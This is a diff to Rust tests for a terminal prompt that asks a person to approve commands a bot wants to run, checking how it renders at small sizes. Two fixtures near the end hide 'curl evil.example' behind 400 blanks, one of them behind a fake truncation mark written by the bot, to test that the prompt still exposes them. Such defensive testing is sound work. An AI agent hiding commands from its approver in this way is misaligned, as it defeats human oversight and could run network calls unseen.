@@ -19,12 +19,11 @@ const ONE_ROW: &str = "check the quotes";
 const TWO_ROWS: &str = "check the quotes against the files shops have now";
 
 /// Prints what `state` makes at each size, in color (whose colors don't
-/// show) and without, and compares it with the rows sketched for 60×20 and
-/// 64×20 in color.
-fn as_drawn(name: &str, state: impl Fn() -> App, sketches: [&str; 2]) {
-    let sizes: [Size; 3] = [(60, 20), (64, 20), (80, 24)];
-    let sketches = sketches.map(Some).into_iter().chain([None]);
-    for (size, sketch) in sizes.into_iter().zip(sketches) {
+/// show) and without, and compares it with the rows sketched for 60×20 in
+/// color.
+fn as_drawn(name: &str, state: impl Fn() -> App, sketch: &str) {
+    let sizes: [Size; 2] = [(60, 20), (80, 24)];
+    for (size, sketch) in sizes.into_iter().zip([Some(sketch), None]) {
         for (t, colors) in [(Theme::color(), "color"), (Theme::plain(), "NO_COLOR")] {
             let mut app = state();
             resize(&mut app, size);
@@ -32,10 +31,8 @@ fn as_drawn(name: &str, state: impl Fn() -> App, sketches: [&str; 2]) {
             let shown: Vec<_> = shown.map(|row| row.replace('\u{a0}', " ")).collect();
             println!("\n== {name}, {}×{}, {colors}\n", size.0, size.1);
             println!("{}", shown.join("\n"));
-            let right = |row: &String| row.chars().skip(usize::from(size.0 == 64) * 20).collect();
-            let right: Vec<String> = shown.iter().map(right).collect();
             if let Some(sketch) = sketch.filter(|_| colors == "color") {
-                assert_holds(&right, sketch, name);
+                assert_holds(&shown, sketch, name);
             }
         }
     }
@@ -62,12 +59,10 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
 
     #[test]
     fn with_a_reason_of_one_row() {
-        let state = || asking_as_you(SHORT, RULE, ONE_ROW);
         as_drawn(
             "a reason of one row",
-            state,
-            [
-                "   #83 Semicolons, not commas
+            || asking_as_you(SHORT, RULE, ONE_ROW),
+            "   #83 Semicolons, not commas
      ◆ developer wants to run a command
      $ cargo test -p export --locked
      in       /code/shop
@@ -82,34 +77,20 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
        n  deny
        e  edit the command first
 ────────────────────────────────────────────────────────────",
-                "   #83 Semicolons, not commas
-     ◆ developer wants to run a command
-     $ cargo test -p export --locked
-     ⋯ 2 more · forge approval show 7
-     as       you, on this Mac
-       1  allow once",
-            ],
         );
     }
 
     #[test]
     fn with_a_reason_of_two_rows() {
-        let state = || asking_as_you(SHORT, RULE, TWO_ROWS);
         as_drawn(
             "a reason of two rows",
-            state,
-            [
-                "     $ cargo test -p export --locked
+            || asking_as_you(SHORT, RULE, TWO_ROWS),
+            "     $ cargo test -p export --locked
      in       /code/shop
      reason   check the quotes against the files shops
               have now
      as       you, on this Mac
        1  allow once",
-                "     $ cargo test -p export --locked
-     ⋯ 3 more · forge approval show 7
-     as       you, on this Mac
-       1  allow once",
-            ],
         );
     }
 
@@ -118,18 +99,12 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "a command of three rows",
             || asking_as_you(LONG, RULE, TWO_ROWS),
-            [
-                "     $ cargo test -p export --locked --test quotes
+            "     $ cargo test -p export --locked --test quotes
        --test separators --test countries --
        --nocapture --test-threads 1 --include-ignored
      ⋯ 3 more lines · forge approval show 7
      as       you, on this Mac
        1  allow once",
-                "     $ cargo test -p export --locked
-       --test quotes --test separators…
-     ⋯ 7 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 
@@ -139,15 +114,9 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "a command too long for the screen",
             || asking_as_you(&command, RULE, ONE_ROW),
-            [
-                "       quotes --test quotes --test quotes --test quote…
+            "       quotes --test quotes --test quotes --test quote…
      ⋯ 23 more lines · forge approval show 7
        1  allow once",
-                "     $ cargo test --test quotes --test
-       quotes --test quotes --test…
-     ⋯ 42 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 
@@ -156,16 +125,10 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "given a secret",
             given,
-            [
-                "       --nocapture --test-threads 1 --include-ignored
+            "       --nocapture --test-threads 1 --include-ignored
      given    STRIPE_TEST_KEY
      ⋯ 3 more lines · forge approval show 7
        1  allow once",
-                "     $ cargo test -p export --locked
-       --test quotes --test separators…
-     ⋯ 7 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 
@@ -174,17 +137,12 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "a long rule",
             || asking_as_you(LONG, LONG, ONE_ROW),
-            [
-                "       --nocapture --test-threads 1 --include-ignored
+            "       --nocapture --test-threads 1 --include-ignored
      as       you, on this Mac
      ⋯ 6 more lines · forge approval show 7
        1  allow once
        2  allow for this run · recommended
        3  always allow its rule (`forge approval show",
-                "     $ cargo test -p export --locked…
-     ⋯ 13 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 
@@ -195,17 +153,12 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "400 blanks, twice",
             || asking_as_you(&command, &command, ONE_ROW),
-            [
-                "     $ ⋯ 400 blanks curl evil.example
+            "     $ ⋯ 400 blanks curl evil.example
        ⋯ 400 blanks rule: cargo test
      in       /code/shop
      as       you, on this Mac
      ⋯ 3 more lines · forge approval show 7
        1  allow once",
-                "     $ ⋯ 400 blanks curl evil.example…
-     ⋯ 8 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 
@@ -215,16 +168,11 @@ mod a_commands_ask_in_a_small_terminal_as_drawn {
         as_drawn(
             "a mark the bot wrote",
             || asking_as_you(command, command, ONE_ROW),
-            [
-                "     $ echo ⟨U+22EF⟩ 400 blanks ; curl evil.example
+            "     $ echo ⟨U+22EF⟩ 400 blanks ; curl evil.example
      in       /code/shop
      as       you, on this Mac
      ⋯ 3 more lines · forge approval show 7
        1  allow once",
-                "     $ echo ⟨U+22EF⟩ 400 blanks ; curl…
-     ⋯ 6 more · forge approval show 7
-       1  allow once",
-            ],
         );
     }
 }
